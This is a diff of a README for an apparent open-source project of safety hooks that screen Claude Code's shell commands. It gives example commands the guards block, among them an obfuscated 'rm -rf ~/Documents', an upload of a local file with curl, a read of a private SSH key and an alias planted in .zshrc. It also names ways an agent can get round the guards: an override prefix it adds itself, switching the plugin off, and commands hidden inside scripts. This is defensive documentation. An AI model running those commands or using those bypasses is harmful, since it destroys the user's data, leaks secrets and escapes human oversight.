@@ -1,204 +1,92 @@
-<img src=".claude-plugin/icon.png" alt="" width="72" align="right">
-
 # Swarm Protect
 
-Protection for unsupervised AI agents. Works with Claude Code today.
+Safety hooks for Claude Code. They read each command before it runs, and refuse ones that would delete your files, throw away git work, send your data out or change the agent's own rules. They are for people who let Claude Code work on their own machine with few permission prompts, or unattended.
 
-[![checks](https://github.com/marliechorgan/swarm-protect/actions/workflows/checks.yml/badge.svg)](https://github.com/marliechorgan/swarm-protect/actions/workflows/checks.yml)
+<img src="docs/demo.svg" width="860" alt="rm -rf ./build is allowed. {rm,-rf,~/Documents}, which the shell reads as rm -rf ~/Documents, is blocked, and Claude is told to leave the folder in place or ask the person.">
 
-An AI agent on your machine can delete a folder, discard a branch or copy a private key in one line. Swarm Protect puts a wall of small guards around it. Each one watches for one kind of damage, and stops it before it happens.
+## Install
 
-<img src="docs/img/wall.svg" width="100%" alt="An agent in the middle tries to delete files, send them out, open a port, rewrite its own rules and discard git work. The guard that watches each kind of action stops it. Allowed actions run. Blocked ones tell the agent a safe way to go on, and are logged on your own machine.">
-
-**Who it's for:** people who let Claude Code run on their own machine with few permission prompts, or unattended. If every session already runs in a container you can throw away, you need this less.
-
-**Try it first.** This reads the shell commands in your own recent Claude Code sessions and prints how many each guard would have blocked. It prints counts only, runs none of the commands and installs nothing. It prints nothing until it has finished: allow a few minutes for every thousand commands, longer on a busy machine.
+You need Claude Code 2.1.295 or later, bash, python3 and git, on macOS or Linux (Windows is untested). In your terminal:
 
 ```bash
-git clone https://github.com/marliechorgan/swarm-protect
-bash swarm-protect/setup.sh replay --days 7
+claude plugin install safety --marketplace marliechorgan/swarm-protect
 ```
 
-**Install** it as a Claude Code plugin, then restart Claude Code. This fetches the plugin from this repo on GitHub, not from your clone:
+Then start a new Claude Code session. The plugin is named `safety`.
+
+**To try it before installing,** run the guards over the commands in your own recent sessions. Nothing is run again; you only see how many each guard would block. Allow a few minutes per thousand commands.
 
 ```bash
-bash swarm-protect/setup.sh install
+git clone https://github.com/marliechorgan/swarm-protect && bash swarm-protect/setup.sh replay --days 7
 ```
 
-**Remove** it. Your settings file stays; Claude Code deletes the plugin's log of blocks with the plugin:
+**Remove it:**
 
 ```bash
-bash swarm-protect/setup.sh uninstall
+claude plugin uninstall safety@swarm-protect
 ```
 
-**Needs** bash, python3 and Claude Code 2.1.295 or later. On an older Claude Code the guards still block, but one that crashes or times out lets the command through. Used daily on macOS; on Linux only the automatic checks run. Not tested on Windows.
+Updates, settings and the stricter macOS install: [docs/install.md](docs/install.md).
 
-## Why it exists
-
-It comes from running a team of AI coding agents every day without reading the code they write. If you don't read the code, trust has to come from what is around the model. That takes three things:
-
-<img src="docs/img/swarm.svg" width="100%" alt="You give a job to a lead agent, which briefs three workers. A fresh checker that did not do the work passes it to you or sends it back. Swarm Protect stands around all of them, between the agents and your files, git history, keys and network.">
-
-1. **Something that stops it.** Swarm Protect is this part.
-2. **A way of working,** written down, so each agent does the job the way you would.
-3. **Checks** by something that didn't do the work.
-
-Parts 2 and 3 are yours to bring; the [claude-setup](https://github.com/marliechorgan/claude-setup) repo has skills for both.
-
-## What it lets you do
-
-- **Leave agents running.** Ordinary work goes through. The kinds of damage in the picture above are refused, whether or not you are watching.
-- **Run many at once.** Every Claude Code session on the machine passes the same guards, and so does every helper agent a session starts.
-- **Change models freely.** The guards read the action, not the model, so a new or untrusted one meets the same wall.
-- **Keep the job moving.** A refusal names a safe next step, so the agent can carry on without you.
-
-It is not a sandbox, and it never approves anything: Claude Code's own permission prompts work as before. What it misses is in [Known limits](#known-limits).
-
-## How it works
-
-<img src="docs/img/gate.svg" width="100%" alt="Claude Code is about to run a command. A hook hands it over as text. A wrapper checks the guard file is whole. The guards judge the command as written, then its plain spelling. Allowed commands carry on. Blocked ones go back to Claude with the reason and a safe next step, and are logged.">
-
-The guards judge what a command would do, not how it is spelled. A command hidden behind a variable, quoting, a wrapper or `sh -c` is followed to what it runs. No model is called: each guard is a script that gives the same answer every time.
-
-Here is one real block. The grey and yellow text is the guard's own output:
-
-<img src="docs/demo.svg" width="860" alt="Claude runs rm -rf ./build and it is allowed. Claude then runs {rm,-rf,~/Documents}, which the shell reads as rm -rf ~/Documents. command-guard blocks it, shows the plain command, and tells Claude to leave the folder in place or ask the person.">
-
-One guard faces the other way. `ingress-guard` reads what comes back from the web, and flags text a person can't see.
-
-## Does it work?
-
-A program attacks the guards with new disguises for dangerous commands. Not every night counts: the loop throws out a night when its own checks fail, and 12 of the 21 nights from 1 to 21 December 2026 were scored.
-
-<img src="docs/img/nightly.svg" width="100%" alt="A loop writes new attacks, proves each one does real damage in a sealed container, runs them at the guards, and fixes what got past. Over six scored nights 32 of 912 got past these guards, and 430 of 912 got past a plain list of banned commands.">
-
-The guards pass their own 2,379 test cases, which proves little. These results count for more, and each says who wrote the test:
-
-| Test, and who wrote it | These guards | A plain list of banned command names |
-|---|---|---|
-| Disguised attacks, new each night, from the maintainer's own attack program (six scored nights on 0.6.1, December 2026) | stopped 880 of 912 | 482 of 912 |
-| Harmless look-alikes from the same nights | blocked 0 of 237 | 106 of 237 |
-| [harness-hook-probe](https://github.com/cdvel/harness-hook-probe), by an independent author (0.6.1) | stopped 49 of 63 | not run |
-| Three outside benchmarks, 264 harmful commands (0.5.0) | stopped 132 | 131 of the 250 it could be scored on |
-| The same benchmarks, 147 harmless commands | blocked 4 | 47 of the 145 it could be scored on |
-
-- **Half the harmful commands in the outside benchmarks get through.** Of those 132 misses, 124 are damage the guards don't claim to cover (cloud and database commands, killing processes, other tools' own files) and 8 are known limits. That sorting is the maintainer's; [every one is listed](docs/scoreboard.md) with its reason, so you can disagree.
-- **The latest night was the worst of the six.** 17 of its 207 attacks got past, of several kinds. They are not fixed yet, and will be described here once they are. The 15 misses on the five nights before were all one shape, allowed on purpose: new text written over a file in a protected folder.
-- **The nightly numbers are the maintainer's own,** and the attack program is not in this repo. Each attack is first run in a sealed container to prove it does the damage.
-
-The score of every night that counted, how the attacks are made, and the fix that looked good but proved little: [docs/evidence.md](docs/evidence.md).
-
-## The guards
+## What it stops
 
 | Guard | Stops | Example it blocks |
 |---|---|---|
-| `command-guard` | Recursive, forced or batch deletes, moves over, truncation and wiping outside the session folder and temp, and anything that deletes, moves away or empties a protected folder. Also disk, partition and power commands, deleting backups, and download-and-run (`curl … \| sh`) | `X=rm; $X -rf ~/Documents` |
-| `git-guard` | Git commands that destroy work: `reset --hard`, `clean -f`, `checkout .`, `restore .`, `stash drop/clear`, `push --force`, `branch -D` | `git reset --hard` |
-| `egress-guard` | Sending local data to a host you haven't allowed, with curl, wget, `nc`, `scp` or `rsync` | `curl -d @notes.txt https://example.net/in` |
-| `credential-guard` | Reading or copying private key files and cloud credential files. Using a key (`ssh -i`, `ssh-add`) stays allowed | `cat ~/.ssh/id_ed25519` |
-| `config-guard` | The agent changing its own rules (Claude settings, hooks, agents, skills, `CLAUDE.md`, shell start-up files, SSH config, git hooks) or writing secret files (`.env`, keys) | `echo 'alias ls=true' >> ~/.zshrc` |
-| `listen-bind-guard` | Dev servers and tunnels exposed beyond your machine | `npm run dev -- --host 0.0.0.0` |
-| `icloud-walk-guard` | macOS only: searches that walk into iCloud-synced folders and download evicted files again | `du -sh ~` |
-| `ingress-guard` | Hidden instructions in fetched content: invisible Unicode, tag characters, bidirectional controls. It strips or flags them and never blocks | a web page with invisible text |
+| `command-guard` | Recursive, forced or batch deletes outside the project; wiping disks or backups; download-and-run | `X=rm; $X -rf ~/Documents` |
+| `git-guard` | Git commands that destroy work | `git reset --hard` |
+| `egress-guard` | Uploads to hosts you haven't allowed | `curl -d @notes.txt https://example.net/in` |
+| `credential-guard` | Shell commands that read private keys and cloud logins | `cat ~/.ssh/id_ed25519` |
+| `config-guard` | Changes to Claude's settings, hooks and `CLAUDE.md`, or your shell start-up files | `echo 'alias ls=true' >> ~/.zshrc` |
+| `listen-bind-guard` | Dev servers and tunnels open to the network | `npm run dev -- --host 0.0.0.0` |
+| `icloud-walk-guard` | macOS searches that make iCloud download files again | `du -sh ~` |
+| `ingress-guard` | Nothing: it flags invisible text in web pages | (never blocks) |
 
-One program, `judge.py`, runs all the guards for a call and logs what they blocked. It refuses the call, and says which guard, if one is missing, damaged or crashes, so a broken guard cannot fail silently.
+[Every guard in full](docs/guards.md).
 
-Which tools each guard runs on, every spelling it follows, and what stays allowed: [docs/guards.md](docs/guards.md).
+## What it does not stop
 
-## How it compares
+This is not a sandbox: an agent that can write and run code can, in principle, do anything your account can.
 
-From each project's own README and docs, and the Claude Code docs, read on 20 December 2026. This compares what they say, not how they score.
-
-| | This project | [dcg](https://github.com/Dicklesworthstone/destructive_command_guard) | [cc-safety-net](https://github.com/kenryu42/claude-code-safety-net) | Claude Code's own [sandbox](https://code.claude.com/docs/en/sandboxing) and [auto mode](https://code.claude.com/docs/en/permission-modes#what-the-classifier-blocks-by-default) |
-|---|---|---|---|---|
-| **Covers** | Deletes, git, uploads, private keys, the agent's own rules, open ports, hidden text in web pages. **No cloud or database commands** | Deletes, git and disks by default. "50+ Security Packs" you can switch on: "Databases, Kubernetes, Docker, AWS/GCP/Azure, Terraform, and more" | "Destructive commands and access to secrets such as SSH keys and `.env` files", in the shell and in file tools. Rulebooks you can add for Terraform, AWS, gcloud and Azure | Sandbox: limits where shell commands can write and which hosts they reach. Auto mode: a model reviews each action, including force pushes, `git reset --hard`, cloud deletes and `terraform destroy` |
-| **Works with** | Claude Code only | Claude Code, Codex, Gemini CLI, Copilot CLI, Cursor and more; also Windows | 16 coding agents, on macOS, Linux and Windows | Claude Code. Sandbox: macOS, Linux and WSL2 |
-| **Install** | Clone, then run a script | `brew install dicklesworthstone/tap/dcg`, then `dcg install` | `npx -y cc-safety-net@latest install` (Node.js 22 or later) | Built in. The sandbox "is off until you turn it on"; auto mode is the starting mode from 2.1.283 |
-| **Can the agent switch it off?** | As a plugin, yes, if it is determined to. With the [managed install](managed/) (macOS, your admin password), no session can | Its README says "a determined attacker can bypass this hook", and lists `DCG_BYPASS=1` and deleting the hook from the settings file as ways round it | Its policy file is protected from the agent; [its docs](https://ccsafetynet.com/docs/guides/known-limitations) say custom rule files are not | Sandbox: it "isn't a security boundary". Claude can rerun a command outside it, in auto mode without asking you, unless you turn on strict mode |
-| **Are its misses published?** | Yes: [every miss on three outside benchmarks](docs/scoreboard.md), and [the known limits](docs/limits.md) | Limits, in its [README](https://github.com/Dicklesworthstone/destructive_command_guard#inherent-limitations); no miss rate there | Limits, [in detail](https://ccsafetynet.com/docs/guides/known-limitations); no miss rate there | Auto mode: yes. Anthropic [reported](https://www.anthropic.com/research/claude-code-auto-mode) in March 2026 that it missed 17% of 52 real overeager actions |
-
-**Pick one of the others** if you need cloud or database rules, use an agent other than Claude Code, or want a one-line install. cc-safety-net also stops reads of `.env` files and reads made with Claude's file tools, which this project does not. **Pick this one** if you want uploads to unlisted hosts refused by default, or guards that an unattended session cannot switch off.
-
-**Expect it to refuse some ordinary work.** Of 412 commands from [NL2Bash](https://github.com/TellinaTool/nl2bash), a public set of shell one-liners, that changed nothing when run in a container, it blocks 50. Try it on your own commands first: that number is the one that matters.
-
-Any hook can be put in managed settings by hand; what this project adds is the installer and the checks around it. These layers also stack: auto mode and the sandbox can stay on.
-
-## Install, update, remove
-
-Run these from the cloned folder.
-
-| To | Plugin | Plugin and the macOS managed copy |
-|---|---|---|
-| Install | `bash setup.sh install` | `bash setup.sh install --managed` |
-| Update | `bash setup.sh update` | `bash setup.sh update --managed` |
-| Remove | `bash setup.sh uninstall` | `bash setup.sh uninstall --managed` |
-
-Install adds two entries to `~/.claude/settings.json`, the marketplace and the plugin; the hooks stay inside the plugin. To install the copy you cloned and read instead of the one on GitHub, run `CLAUDE_SAFETY_SOURCE="$PWD" bash setup.sh install`.
-
-Install and update end in a self-test and exit non-zero if a guard fails it. The self-test hands each guard one harmless and one must-block sample, plus one re-spelled delete that only the second look catches.
-
-A plugin's hooks can be switched off by a determined agent. The `--managed` forms close that on macOS: they install a root-owned copy that no session can turn off. They need your password and your own terminal, not a Claude session. See [managed/](managed/).
-
-Three more commands, all read-only:
-
-- `bash setup.sh doctor` prints every place a guard is wired, each hook's timeout and failure setting, and flags a guard that runs twice or a missing file.
-- `bash setup.sh selftest` runs the self-test alone.
-- `bash setup.sh replay --days 7` runs the guards over your own recent commands and prints how many each would have blocked, so you can see the cost before you switch them on. It covers the whole of every session active in those days. It prints counts only, never a command, and leaves out the few extra blocks that come from the second, plain-spelling look. `--unattended` counts with the stricter rules for unattended runs.
-
-Inside Claude Code the install is `/plugin marketplace add marliechorgan/swarm-protect` then `/plugin install safety@swarm-protect`; run `bash setup.sh check` afterwards. Claude can also [install it and walk you through the settings](docs/setup-with-claude.md). This project was called `claude-safety-guards` until December 2026: [how to move](docs/moving-from-claude-safety-guards.md). Coming from the older `claude-setup` plugin: [how to move](docs/moving-from-claude-setup.md).
-
-There is no warn-only mode yet, one that logs what it would block and blocks nothing. [The design for one](docs/trial-mode.md) is written; until it is built, `replay` is the way to see the cost first.
-
-## Settings
-
-Copy `config.example.json` to `~/.config/claude-safety/config.json` and edit it. It holds:
-
-- the folders that must never be deleted, and where deletes are fine
-- your agent's control files, and secret file patterns
-- the hosts data may be sent to
-- the folders iCloud syncs
-- the credential files an agent must not read (`credential_paths`; `[]` switches `credential-guard` off)
-
-The example allows no upload hosts. Add one only when the agent genuinely needs to send data there, because a code-hosting or package API also accepts uploads: allowing `api.github.com` lets an agent post any file to a public gist. Every key and its default is in [CONTRACT.md](CONTRACT.md).
-
-**Letting one command through.** A blocked command can be re-run with the prefix `CLAUDE_GUARD_OVERRIDE='why' `, and the reason is logged. Be clear about what this is: Claude writes the commands, so it can add the prefix too. It's a logged speed bump that makes the agent stop and state a reason, not a lock. It is never accepted for the agent's own settings, hooks or instructions (config-guard), or for the hard floors (protected folders, disks, backups).
-
-**Unattended runs.** Set `CLAUDE_SAFETY_UNATTENDED=1` for scheduled and headless runs. All overrides are refused there, because nobody is present to mean them.
-
-## Set it up well
-
-Guards are one layer, and no single layer is enough. The short version:
-
-1. Permission allow and deny lists match text, so they are easy to get round. Use them for fewer prompts, not for safety.
-2. Use the managed install on macOS, so an agent cannot switch the guards off.
-3. Keep secrets out of files the agent reads, and use a separate, logged-out browser for general browsing.
-4. For untrusted work (a stranger's repository, a scraped page you'll act on), use a container or a separate machine account.
-
-All ten layers, weakest first, and what each is good for: [docs/layers.md](docs/layers.md).
-
-## Known limits
-
-An agent that can write and run code can in principle do anything your user account can. Guards raise the cost and catch the common and the accidental. The main things they do not do:
-
-- **A script file is judged by how it is run, not by what is inside it.** The same goes for text built by `sed` or `awk` and piped into `sh`.
-- **New text can be written over a file in a protected folder.** `echo x > ~/Documents/notes.txt` is allowed; deleting or emptying the file is refused.
-- **One named file can still be deleted.** `rm ~/notes.txt`, with no `-r` or `-f` and outside a protected folder, is ordinary work and is allowed.
 - **Cloud, database and deploy commands** (`aws`, `kubectl`, `terraform`, `psql`) are not judged.
-- **Printing a token** (`gh auth token`, `echo $GITHUB_TOKEN`) is not stopped, and `credential-guard` is not wired to Claude's Read tool.
-- **Publishing** with `git push` (other than a force-push), `npm publish` or `twine upload` is not judged.
-- **Harmless deletes outside the session folder are refused too.** `rm -rf ~/.cache/pip` is blocked until you add the folder to `delete_allowed_roots`.
-- **Speed.** On one busy Mac a shell command waited 0.36 seconds for all the guards (median). On an overloaded machine it waits longer; being busy is never a reason to refuse.
+- **Scripts are not read.** A guard sees `python3 fix.py`, not what is inside the file.
+- **Some file damage gets through.** Overwriting a file is allowed, and so is deleting one named file outside the protected folders (`~/Documents`, `~/Desktop`, `~/.ssh` and others).
+- **Some secrets can still be read:** `.env` files, printed tokens (`gh auth token`), and anything opened with Claude's Read tool.
+- **Publishing** with `git push` (except a force-push) or `npm publish` is not judged.
+- **Claude can override many blocks itself** by adding [a prefix](docs/install.md#settings) with a reason, which is logged. It can't for protected folders, disks, backups or its own rules. `CLAUDE_SAFETY_UNATTENDED=1` refuses every override.
+- **A determined agent can still switch the plugin off,** despite `config-guard`. The macOS [managed install](managed/) prevents it.
 
-The full list, with every spelling that is and is not followed: [docs/limits.md](docs/limits.md).
+It also refuses some harmless work: `rm -rf ~/.cache/pip` is blocked until you allow that folder. [All known limits](docs/limits.md).
 
-## Test it
+## How well it works
 
-`python3 tests/run_cases.py` runs every guard against its test cases. Nothing in a case is ever executed. The other checks, and what is in each folder: [docs/developing.md](docs/developing.md).
+**Tests other people wrote:**
 
-## Contributing and licences
+| Test | Version | Result |
+|---|---|---|
+| [laya-guard's benchmark](https://github.com/scs0209/laya-guard/tree/main/bench) | 0.6.1 | Stopped 7 of 13 commands from real incidents and 28 of 30 disguised ones; allowed 50 of 50 everyday ones |
+| [harness-hook-probe](https://github.com/cdvel/harness-hook-probe) | 0.6.1 | Stopped 49 of 63 |
+| [Three outside benchmarks](docs/scoreboard.md), one an earlier laya-guard set | 0.5.0 | Stopped 132 of 264 harmful commands; blocked 4 of 147 harmless ones |
 
-Bug reports, guard bypasses and new test cases are the most useful contributions: see [CONTRIBUTING.md](CONTRIBUTING.md), and [SECURITY.md](SECURITY.md) for reporting a way round a guard.
+We sent in the laya-guard result; its maintainer merged it, then re-ran it on their own machine with the same answers. Five of our eight misses are cloud or database deletes. Two other guards there stopped or asked about all 43 commands. We ran the other tests ourselves.
 
-Swarm Protect is an independent project. It is not made or endorsed by Anthropic.
+Of the 132 misses in the third row, we count 124 as damage we don't claim to cover and 8 as known limits ([all listed](docs/scoreboard.md)).
 
-Everything here is MIT ([LICENSE](LICENSE)) except `guards/command-guard.sh`, which is derived from the command-safety rules of [Tura](https://github.com/Tura-AI/tura) and is therefore licensed AGPL-3.0-or-later ([guards/LICENSE-AGPL-3.0.txt](guards/LICENSE-AGPL-3.0.txt)). You can use it freely; if you distribute a modified version, share your changes under the same licence.
+**Our own test, so trust it less.** Our attack program disguises dangerous commands in new ways, and first proves in a container that each does damage. Over six scored nights in December 2026, version 0.6.1 stopped 880 of 912 and blocked 0 of 237 harmless look-alikes. The latest of the six was the worst: 17 of 207 got past. [Method and every scored night](docs/evidence.md). Passing our own 2,379 test cases proves little.
+
+## How it works
+
+1. Claude Code hands each shell command, file edit and web fetch to the guards before it runs.
+2. The guards work out what a command would do, looking through variables, quotes, wrappers and `sh -c`.
+3. A block tells Claude why, and what to do instead. Otherwise Claude Code's own permission rules apply.
+4. Each guard is a script with fixed rules. No AI model is called.
+5. If a guard is missing, damaged or crashes, the command is refused.
+
+This adds about 0.2 seconds to a shell command (195 ms, timed by laya-guard's maintainer), and more on a busy machine.
+
+## More
+
+[Comparison with other guards](docs/comparison.md) · [Other layers to add](docs/layers.md) · [Rules every guard follows](CONTRACT.md) · [Running the tests](docs/developing.md) · [Contributing](CONTRIBUTING.md)
+
+**Found a way past a guard?** Report it privately: [SECURITY.md](SECURITY.md).
+
+**Licence:** [MIT](LICENSE), except `guards/command-guard.sh`, which comes from [Tura](https://github.com/Tura-AI/tura) and is [AGPL-3.0-or-later](guards/LICENSE-AGPL-3.0.txt). Not made or endorsed by Anthropic.
